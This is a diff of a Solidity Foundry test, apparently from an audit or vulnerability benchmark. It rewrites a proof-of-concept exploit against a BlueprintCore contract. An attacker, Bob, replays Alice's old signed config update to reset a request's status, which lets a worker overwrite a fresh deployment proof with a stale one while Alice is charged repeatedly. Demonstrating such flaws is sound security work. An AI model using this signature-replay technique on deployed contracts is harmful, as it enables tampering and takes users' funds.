@@ -2,74 +2,84 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_112_L02_r1 is ExhibitHarness {
-    address internal alice;
-    address internal bob;
-    address internal worker;
-    MockERC721 internal nft;
-    bytes32 internal P;
-    string internal cfg;
-    string internal url;
-    bytes32 internal requestID;
-    bytes internal sig;
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100);
+    }
+
+    function _createAndPickup(address alice) private returns (bytes32 requestID) {
+        vm.prank(alice);
+        requestID = blueprint.createAgentWithToken(
+            projectId, "proposal", address(0), "server", address(mockToken)
+        );
+
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, requestID);
+    }
+
+    function _signConfig(uint256 pk, string memory cfg) private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(
+            projectId, cfg, "app.crestal.network"
+        );
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
+        return abi.encodePacked(r, s, v);
+    }
+
+    function _updateWithSig(
+        address caller,
+        bytes32 requestID,
+        string memory cfg,
+        bytes memory sig
+    ) private {
+        vm.prank(caller);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), projectId, requestID, cfg, sig
+        );
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
 
-        alice = vm.addr(0xA11CE);
-        bob = address(0xB0B);
-        worker = address(0x1234);
-        P = keccak256("cross-function-project");
-        cfg = "base64ProposalData";
-        url = "app.crestal.network";
+        uint256 alicePk = 0xA11CE;
+        address alice = vm.addr(alicePk);
+        address bob = address(0xB0B);
 
-        _setup();
-        _attack();
-    }
+        _setupPayment();
 
-    function _setup() private {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(alice, 1);
-        blueprint.addWhitelistAddress(alice);
-        blueprint.addPaymentAddress(address(mockToken));
+        mockToken.mint(alice, 1000);
+        vm.prank(alice);
+        mockToken.approve(address(blueprint), 1000);
 
-        bytes32 digest = blueprint.getRequestDeploymentDigest(P, cfg, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        sig = abi.encodePacked(r, s, v);
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
 
-        // Relayer submits Alice's signed agent creation (deployment request digest).
-        vm.prank(bob);
-        requestID = blueprint.createAgentWithWhitelistUsersWithSig(P, cfg, address(0), url, 1, sig);
+        bytes32 requestID = _createAndPickup(alice);
 
-        // Worker picks up and submits proof -> status GeneratedProof.
-        vm.prank(worker);
-        blueprint.submitDeploymentRequest(P, requestID);
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(P, requestID, "proof-v1");
-    }
+        string memory oldCfg = "old-config";
+        string memory newCfg = "new-config";
+        bytes memory oldSig = _signConfig(alicePk, oldCfg);
+        bytes memory newSig = _signConfig(alicePk, newCfg);
 
-    function _attack() private {
-        (BlueprintCore.Status stBefore,) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint8(stBefore), uint8(BlueprintCore.Status.GeneratedProof), "precondition status");
+        _updateWithSig(bob, requestID, oldCfg, oldSig);
+        _updateWithSig(bob, requestID, newCfg, newSig);
 
-        // Bob replays the exact same signature into the update-config entrypoint.
-        bytes memory data = abi.encodeCall(
-            BlueprintCore.updateWorkerDeploymentConfigWithSig,
-            (address(mockToken), P, requestID, cfg, sig)
-        );
-        bool ok = _bypass("crossFunctionReplay", address(blueprint), data);
-        assertTrue(ok, "cross-function replay failed");
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projectId, requestID, "new-proof");
+        assertEq(blueprint.getDeploymentProof(requestID), "new-proof");
 
-        (BlueprintCore.Status stAfter,) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint8(stAfter), uint8(BlueprintCore.Status.Pickup), "status not reset to Pickup");
+        // Replay the old signed update; this resets GeneratedProof -> Pickup.
+        _updateWithSig(bob, requestID, oldCfg, oldSig);
 
-        // Worker can now overwrite the previously submitted proof.
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(P, requestID, "proof-v2");
-        assertEq(blueprint.getDeploymentProof(requestID), "proof-v2", "proof not overwritten");
+        // Worker can now overwrite the fresh proof with a stale one.
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projectId, requestID, "stale-proof");
+
+        assertEq(blueprint.getDeploymentProof(requestID), "stale-proof");
+        assertEq(mockToken.balanceOf(alice), 700);
     }
 }
